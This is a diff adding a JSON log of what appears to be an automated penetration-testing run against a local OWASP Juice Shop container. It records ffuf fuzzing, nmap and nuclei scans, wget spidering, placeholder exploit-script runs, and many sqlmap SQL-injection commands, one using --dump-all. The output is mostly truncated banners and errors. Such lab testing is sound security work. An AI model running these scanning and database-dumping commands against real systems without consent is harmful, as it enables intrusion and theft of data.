+      "technique": "directorydiscovery",
+      "command": [
+        "ffuf",
+        "-u",
+        "http://juice-shop:3000/FUZZ",
+        "-w",
+        "/usr/share/wordlists/dirb/common.txt",
+        "-o",
+        "/root/output/ffuf_juice-shop.json",
+        "-of",
+        "json",
+        "-e",
+        ".git,.env"
+      ],
+      "result_excerpt": "docker exec kali ffuf -u http://juice-shop:3000/FUZZ -w /usr/share/wordlists/dirb/common.txt -o /root/output/ffuf_juice-shop.json -of json -e .git,.env exited 1: Encountered error(s): 1 errors occurred.\n\t* stat /usr/share/wordlists/dirb/common.txt: no such file or directory\n\nEncountered error(s): 1 errors occurred.\n\t* stat /usr/share/wordlists/dirb/common.txt: no such file or directory"
+    },
+    {
+      "technique": "directorydiscovery",
+      "command": [
+        "ffuf",
+        "-u",
+        "http://juice-shop:3000/FUZZ",
+        "-w",
+        "/usr/share/wordlists/dirb/common.txt",
+        "-o",
+        "/root/output/ffuf_juice-shop.json",
+        "-of",
+        "json"
+      ],
+      "result_excerpt": "docker exec kali ffuf -u http://juice-shop:3000/FUZZ -w /usr/share/wordlists/dirb/common.txt -o /root/output/ffuf_juice-shop.json -of json exited 1: Encountered error(s): 1 errors occurred.\n\t* stat /usr/share/wordlists/dirb/common.txt: no such file or directory\n\nEncountered error(s): 1 errors occurred.\n\t* stat /usr/share/wordlists/dirb/common.txt: no such file or directory"
+    },
+    {
+      "technique": "exploit_finding",
+      "command": [
+        "python3",
+        "<exploit_script>"
+      ],
+      "result_excerpt": "<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>Error: Unexpected path: /rest/admin?id=1</title>\n    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\", \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\n  background-repeat: no-repeat;\n  color: #555;\n  -webkit-font-smoothing: antialiased;\n}\nh1, h2 {\n"
+    },
+    {
+      "technique": "exploit_finding",
+      "command": [
+        "python3",
+        "<exploit_script>"
+      ],
+      "result_excerpt": "<RequestsCookieJar[]>\n"
+    },
+    {
+      "technique": "exploit_finding",
+      "command": [
+        "python3",
+        "<exploit_script>"
+      ],
+      "result_excerpt": "<RequestsCookieJar[]>\n"
+    },
+    {
+      "technique": "exploit_finding",
+      "command": [
+        "python3",
+        "<exploit_script>"
+      ],
+      "result_excerpt": "<RequestsCookieJar[]>\n"
+    },
+    {
+      "technique": "exploit_finding",
+      "command": [
+        "python3",
+        "<exploit_script>"
+      ],
+      "result_excerpt": "Status Code: 200\nResponse Headers: {'Access-Control-Allow-Origin': '*', 'X-Content-Type-Options': 'nosniff', 'X-Frame-Options': 'SAMEORIGIN', 'Feature-Policy': \"payment 'self'\", 'X-Recruiting': '/#/jobs', 'Accept-Ranges': 'bytes', 'Cache-Control': 'public, max-age=0', 'Last-Modified': 'Mon, 16 Nov 2026 22:37:50 GMT', 'ETag': 'W/\"124fa-1a1e6826fa9\"', 'Content-Type': 'text/html; charset=UTF-8', 'Vary': 'Accept-Encoding', 'Content-Encoding': 'gzip', 'Date': 'Mon, 16 Nov 2026 22:38:07 GMT', 'Connect"
+    },
+    {
+      "technique": "nmap",
+      "command": [
+        "nmap",
+        "-p-",
+        "-sV",
+        "-oX",
+        "-",
+        "juice-shop"
+      ],
+      "result_excerpt": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE nmaprun>\n<?xml-stylesheet href=\"file:///usr/share/nmap/nmap.xsl\" type=\"text/xsl\"?>\n<!-- Nmap 7.991 scan initiated Mon Nov 16 22:28:19 2026 as: /usr/lib/nmap/nmap -p- -sV -oX - juice-shop -->\n<nmaprun scanner=\"nmap\" args=\"/usr/lib/nmap/nmap -p- -sV -oX - juice-shop\" start=\"1794868099\" startstr=\"Mon Nov 16 22:28:19 2026\" version=\"7.991\" xmloutputversion=\"1.05\">\n<scaninfo type=\"syn\" protocol=\"tcp\" numservices=\"65535\" services=\"1-65535\"/>\n<verbose lev"
+    },
+    {
+      "technique": "nuclei",
+      "command": [
+        "nuclei",
+        "-u",
+        "http://juice-shop:3000",
+        "-jsonl",
+        "-o",
+        "/root/output/nuclei_juice-shop.jsonl",
+        "-silent",
+        "-severity",
+        "medium,high",
+        "-tags",
+        "auth"
+      ],
+      "result_excerpt": ""
+    },
+    {
+      "technique": "nuclei",
+      "command": [
+        "nuclei",
+        "-u",
+        "http://juice-shop:3000",
+        "-jsonl",
+        "-o",
+        "/root/output/nuclei_juice-shop.jsonl",
+        "-silent",
+        "-severity",
+        "medium",
+        "-tags",
+        "exposure,misconfig"
+      ],
+      "result_excerpt": ""
+    },
+    {
+      "technique": "nuclei",
+      "command": [
+        "nuclei",
+        "-u",
+        "http://juice-shop:3000",
+        "-jsonl",
+        "-o",
+        "/root/output/nuclei_juice-shop.jsonl",
+        "-silent",
+        "-severity",
+        "medium,high",
+        "-tags",
+        "exposure,misconfig"
+      ],
+      "result_excerpt": ""
+    },
+    {
+      "technique": "nuclei",
+      "command": [
+        "nuclei",
+        "-u",
+        "http://juice-shop:3000",
+        "-jsonl",
+        "-o",
+        "/root/output/nuclei_juice-shop.jsonl",
+        "-silent",
+        "-tags",
+        "exposure,misconfig"
+      ],
+      "result_excerpt": "{\"template\":\"http/exposures/apis/swagger-api.yaml\",\"template-url\":\"https://cloud.projectdiscovery.io/public/swagger-api\",\"template-id\":\"swagger-api\",\"template-path\":\"/root/nuclei-templates/http/exposures/apis/swagger-api.yaml\",\"info\":{\"name\":\"Public Swagger API - Detect\",\"author\":[\"pdteam\",\"c-sh0\",\"amirhossein raeisi\",\"eduardo quintanilha\"],\"tags\":[\"exposure\",\"api\",\"swagger\",\"discovery\"],\"description\":\"Public Swagger API was detected.\\n\",\"reference\":[\"https://swagger.io/\"],\"severity\":\"info\",\"met"
+    },
+    {
+      "technique": "nuclei",
+      "command": [
+        "nuclei",
+        "-u",
+        "http://juice-shop:3000",
+        "-jsonl",
+        "-o",
+        "/root/output/nuclei_juice-shop.jsonl",
+        "-silent",
+        "-severity",
+        "high"
+      ],
+      "result_excerpt": "{\"template\":\"http/exposures/apis/swagger-api.yaml\",\"template-url\":\"https://cloud.projectdiscovery.io/public/swagger-api\",\"template-id\":\"swagger-api\",\"template-path\":\"/root/nuclei-templates/http/exposures/apis/swagger-api.yaml\",\"info\":{\"name\":\"Public Swagger API - Detect\",\"author\":[\"pdteam\",\"c-sh0\",\"amirhossein raeisi\",\"eduardo quintanilha\"],\"tags\":[\"exposure\",\"api\",\"swagger\",\"discovery\"],\"description\":\"Public Swagger API was detected.\\n\",\"reference\":[\"https://swagger.io/\"],\"severity\":\"info\",\"met"
+    },
+    {
+      "technique": "nuclei",
+      "command": [
+        "nuclei",
+        "-u",
+        "http://juice-shop:3000",
+        "-jsonl",
+        "-o",
+        "/root/output/nuclei_juice-shop.jsonl",
+        "-silent"
+      ],
+      "result_excerpt": "{\"template\":\"http/exposures/apis/swagger-api.yaml\",\"template-url\":\"https://cloud.projectdiscovery.io/public/swagger-api\",\"template-id\":\"swagger-api\",\"template-path\":\"/root/nuclei-templates/http/exposures/apis/swagger-api.yaml\",\"info\":{\"name\":\"Public Swagger API - Detect\",\"author\":[\"pdteam\",\"c-sh0\",\"amirhossein raeisi\",\"eduardo quintanilha\"],\"tags\":[\"exposure\",\"api\",\"swagger\",\"discovery\"],\"description\":\"Public Swagger API was detected.\\n\",\"reference\":[\"https://swagger.io/\"],\"severity\":\"info\",\"met"
+    },
+    {
+      "technique": "spidering",
+      "command": [
+        "bash",
+        "-c",
+        "wget -r -l 2 --no-parent -nv -P /tmp/wget_spider_juice-shop http://juice-shop:3000 2>&1"
+      ],
+      "result_excerpt": "2026-11-16 22:28:37 URL:http://juice-shop:3000/ [75002/75002] -> \"/tmp/wget_spider_juice-shop/juice-shop:3000/index.html\" [1]\n2026-11-16 22:28:37 URL:http://juice-shop:3000/robots.txt [28/28] -> \"/tmp/wget_spider_juice-shop/juice-shop:3000/robots.txt\" [1]\n2026-11-16 22:28:37 URL:http://juice-shop:3000/assets/public/favicon_js.ico [15086/15086] -> \"/tmp/wget_spider_juice-shop/juice-shop:3000/assets/public/favicon_js.ico\" [1]\n2026-11-16 22:28:37 URL:http://juice-shop:3000/styles.css [640162/640162"
+    },
+    {
+      "technique": "spidering",
+      "command": [
+        "bash",
+        "-c",
+        "wget -r -l 2 --no-parent -nv -P /tmp/wget_spider_juice-shop http://juice-shop:3000 2>&1"
+      ],
+      "result_excerpt": "2026-11-16 22:29:36 URL:http://juice-shop:3000/ [75002/75002] -> \"/tmp/wget_spider_juice-shop/juice-shop:3000/index.html\" [1]\n2026-11-16 22:29:36 URL:http://juice-shop:3000/robots.txt [28/28] -> \"/tmp/wget_spider_juice-shop/juice-shop:3000/robots.txt\" [1]\n2026-11-16 22:29:36 URL:http://juice-shop:3000/assets/public/favicon_js.ico [15086/15086] -> \"/tmp/wget_spider_juice-shop/juice-shop:3000/assets/public/favicon_js.ico\" [1]\n2026-11-16 22:29:36 URL:http://juice-shop:3000/styles.css [640162/640162"
+    },
+    {
+      "technique": "spidering",
+      "command": [
+        "bash",
+        "-c",
+        "wget -r -l 3 --no-parent -nv -P /tmp/wget_spider_juice-shop http://juice-shop:3000 2>&1"
+      ],
+      "result_excerpt": "2026-11-16 22:33:33 URL:http://juice-shop:3000/ [75002/75002] -> \"/tmp/wget_spider_juice-shop/juice-shop:3000/index.html\" [1]\n2026-11-16 22:33:33 URL:http://juice-shop:3000/robots.txt [28/28] -> \"/tmp/wget_spider_juice-shop/juice-shop:3000/robots.txt\" [1]\n2026-11-16 22:33:33 URL:http://juice-shop:3000/assets/public/favicon_js.ico [15086/15086] -> \"/tmp/wget_spider_juice-shop/juice-shop:3000/assets/public/favicon_js.ico\" [1]\n2026-11-16 22:33:33 URL:http://juice-shop:3000/styles.css [640162/640162"
+    },
+    {
+      "technique": "sqli_exploit",
+      "command": [
+        "sqlmap",
+        "-u",
+        "http://juice-shop:3000/rest/products/search?q=test",
+        "--batch",
+        "--dump-all",
+        "--exclude-sysdbs",
+        "--output-dir=/root/output/sqlmap",
+        "--random-agent"
+      ],
+      "result_excerpt": "        ___\n       __H__\n ___ ___[)]_____ ___ ___  {1.10.11#pip}\n|_ -| . [.]     | .'| . |\n|___|_  [\"]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n[*] starting @ 22:38:17 /2026-11-16/\n\n[22:"
+    },
+    {
+      "technique": "sqli",
+      "command": [
+        "sqlmap",
+        "-u",
+        "http://juice-shop:3000/rest/user/authentication-details/?id=1",
+        "--batch",
+        "--level=3",
+        "--risk=2",
+        "--output-dir=/root/output/sqlmap",
+        "--random-agent"
+      ],
+      "result_excerpt": "        ___\n       __H__\n ___ ___[(]_____ ___ ___  {1.10.11#pip}\n|_ -| . [.]     | .'| . |\n|___|_  [,]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n[*] starting @ 22:29:46 /2026-11-16/\n\n[22:"
+    },
+    {
+      "technique": "sqli",
+      "command": [
+        "sqlmap",
+        "-u",
+        "http://juice-shop:3000/api/Products?id=1",
+        "--batch",
+        "--level=3",
+        "--risk=2",
+        "--output-dir=/root/output/sqlmap",
+        "--random-agent"
+      ],
+      "result_excerpt": "        ___\n       __H__\n ___ ___[)]_____ ___ ___  {1.10.11#pip}\n|_ -| . [\"]     | .'| . |\n|___|_  [,]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n[*] starting @ 22:28:49 /2026-11-16/\n\n[22:"
+    },
+    {
+      "technique": "sqli",
+      "command": [
+        "sqlmap",
+        "-u",
+        "http://juice-shop:3000/rest/user/whoami?id=1",
+        "--batch",
+        "--level=3",
+        "--risk=2",
+        "--output-dir=/root/output/sqlmap",
+        "--random-agent"
+      ],
+      "result_excerpt": "        ___\n       __H__\n ___ ___[.]_____ ___ ___  {1.10.11#pip}\n|_ -| . [,]     | .'| . |\n|___|_  [']_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n[*] starting @ 22:29:49 /2026-11-16/\n\n[22:"
+    },
+    {
+      "technique": "sqli",
+      "command": [
+        "sqlmap",
+        "-u",
+        "http://juice-shop:3000/rest/admin?id=1",
+        "--batch",
+        "--level=3",
+        "--risk=2",
+        "--output-dir=/root/output/sqlmap",
+        "--random-agent"
+      ],
+      "result_excerpt": "        ___\n       __H__\n ___ ___[\"]_____ ___ ___  {1.10.11#pip}\n|_ -| . [)]     | .'| . |\n|___|_  [)]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n[*] starting @ 22:29:49 /2026-11-16/\n\n[22:"
+    },
+    {
+      "technique": "sqli",
+      "command": [
+        "sqlmap",
+        "-u",
+        "http://juice-shop:3000/rest/user/reset-password?id=1",
+        "--batch",
+        "--level=3",
+        "--risk=2",
+        "--output-dir=/root/output/sqlmap",
+        "--random-agent"
+      ],
+      "result_excerpt": "        ___\n       __H__\n ___ ___[.]_____ ___ ___  {1.10.11#pip}\n|_ -| . [(]     | .'| . |\n|___|_  [\"]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n[*] starting @ 22:32:36 /2026-11-16/\n\n[22:"
+    },
+    {
+      "technique": "sqli",
+      "command": [
+        "sqlmap",
+        "-u",
+        "http://juice-shop:3000/rest/user/login?id=1",
+        "--batch",
+        "--level=3",
+        "--risk=2",
+        "--output-dir=/root/output/sqlmap",
+        "--random-agent"
+      ],
+      "result_excerpt": "        ___\n       __H__\n ___ ___[\"]_____ ___ ___  {1.10.11#pip}\n|_ -| . [)]     | .'| . |\n|___|_  [.]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n[*] starting @ 22:32:36 /2026-11-16/\n\n[22:"
+    },
+    {
+      "technique": "sqli",
+      "command": [
+        "sqlmap",
+        "-u",
+        "http://juice-shop:3000/api/Orders?id=1",
+        "--batch",
+        "--level=3",
+        "--risk=2",
+        "--output-dir=/root/output/sqlmap",
+        "--random-agent"
+      ],
+      "result_excerpt": "        ___\n       __H__\n ___ ___[,]_____ ___ ___  {1.10.11#pip}\n|_ -| . [(]     | .'| . |\n|___|_  [)]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n[*] starting @ 22:28:49 /2026-11-16/\n\n[22:"
+    },
+    {
+      "technique": "sqli",
+      "command": [
+        "sqlmap",
+        "-u",
+        "http://juice-shop:3000/rest/products/search?q=test",
+        "--batch",
+        "--level=3",
+        "--risk=2",
+        "--output-dir=/root/output/sqlmap",
+        "--random-agent"
+      ],
+      "result_excerpt": "        ___\n       __H__\n ___ ___[)]_____ ___ ___  {1.10.11#pip}\n|_ -| . [)]     | .'| . |\n|___|_  [(]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n[*] starting @ 22:33:03 /2026-11-16/\n\n[22:"
+    },
+    {
+      "technique": "sqli",
+      "command": [
+        "sqlmap",
+        "-u",
+        "http://juice-shop:3000/api/Orders",
+        "--batch",
+        "--level=3",
+        "--risk=2",
+        "--output-dir=/root/output/sqlmap",
+        "--random-agent"
+      ],
+      "result_excerpt": "        ___\n       __H__\n ___ ___[.]_____ ___ ___  {1.10.11#pip}\n|_ -| . [\"]     | .'| . |\n|___|_  [\"]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n[*] starting @ 22:33:03 /2026-11-16/\n\n[22:"
+    },
+    {
+      "technique": "sqli",
+      "command": [
+        "sqlmap",
+        "-u",
+        "http://juice-shop:3000/api/Products",
+        "--batch",
+        "--level=3",
+        "--risk=2",
+        "--output-dir=/root/output/sqlmap",
+        "--random-agent"
+      ],
+      "result_excerpt": "        ___\n       __H__\n ___ ___[']_____ ___ ___  {1.10.11#pip}\n|_ -| . [,]     | .'| . |\n|___|_  [)]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n[*] starting @ 22:33:03 /2026-11-16/\n\n[22:"
+    },
+    {
+      "technique": "sqli",
+      "command": [
+        "sqlmap",
+        "-u",
+        "http://juice-shop:3000/api/Feedbacks?id=1",
+        "--batch",
+        "--level=3",
+        "--risk=2",
+        "--output-dir=/root/output/sqlmap",
+        "--random-agent"
+      ],
+      "result_excerpt": "        ___\n       __H__\n ___ ___[,]_____ ___ ___  {1.10.11#pip}\n|_ -| . [(]     | .'| . |\n|___|_  [']_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n[*] starting @ 22:33:05 /2026-11-16/\n\n[22:"
+    },
+    {
+      "technique": "sqli",
+      "command": [
+        "sqlmap",
+        "-u",
+        "http://juice-shop:3000/api/BasketItems?id=1",
+        "--batch",
+        "--level=3",
+        "--risk=2",
+        "--output-dir=/root/output/sqlmap",
+        "--random-agent"
+      ],
+      "result_excerpt": "        ___\n       __H__\n ___ ___[.]_____ ___ ___  {1.10.11#pip}\n|_ -| . [\"]     | .'| . |\n|___|_  [,]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n[*] starting @ 22:33:08 /2026-11-16/\n\n[22:"
+    },
+    {
+      "technique": "sqli",
+      "command": [
+        "sqlmap",
+        "-u",
+        "http://juice-shop:3000/api/Users?id=1",
+        "--batch",
+        "--level=3",
+        "--risk=2",
+        "--output-dir=/root/output/sqlmap",
+        "--random-agent"
+      ],
+      "result_excerpt": "        ___\n       __H__\n ___ ___[']_____ ___ ___  {1.10.11#pip}\n|_ -| . [.]     | .'| . |\n|___|_  [)]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n[*] starting @ 22:33:08 /2026-11-16/\n\n[22:"
+    },
+    {
+      "technique": "sqli",
+      "command": [
+        "sqlmap",
+        "-u",
+        "http://juice-shop:3000/rest/products/search?q=test",
+        "--batch",
+        "--level=3",
+        "--risk=2",
+        "--output-dir=/root/output/sqlmap",
+        "--random-agent"
+      ],
+      "result_excerpt": "        ___\n       __H__\n ___ ___[\"]_____ ___ ___  {1.10.11#pip}\n|_ -| . [(]     | .'| . |\n|___|_  [']_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n[*] starting @ 22:38:08 /2026-11-16/\n\n[22:"
+    },
+    {
+      "technique": "sqli",
+      "command": [
+        "sqlmap",
+        "-u",
+        "http://juice-shop:3000/rest/products/search?q=test'",
+        "--batch",
+        "--level=5",
+        "--risk=3",
+        "--output-dir=/root/output/sqlmap",
+        "--random-agent"
+      ],
+      "result_excerpt": "        ___\n       __H__\n ___ ___[(]_____ ___ ___  {1.10.11#pip}\n|_ -| . [']     | .'| . |\n|___|_  [.]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n[*] starting @ 22:38:13 /2026-11-16/\n\n[22:"
+    },
+    {
+      "technique": "sqli",
+      "command": [
+        "sqlmap",
+        "-u",
+        "http://juice-shop:3000/rest/products/search?q=test%27",
+        "--batch",
+        "--level=5",
+        "--risk=3",
+        "--output-dir=/root/output/sqlmap",
+        "--random-agent"
+      ],
+      "result_excerpt": "        ___\n       __H__\n ___ ___[)]_____ ___ ___  {1.10.11#pip}\n|_ -| . [\"]     | .'| . |\n|___|_  [(]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n[*] starting @ 22:38:15 /2026-11-16/\n\n[22:"
+    }
+  ],
+  "final_message": null,
+  "final_error": null
+}
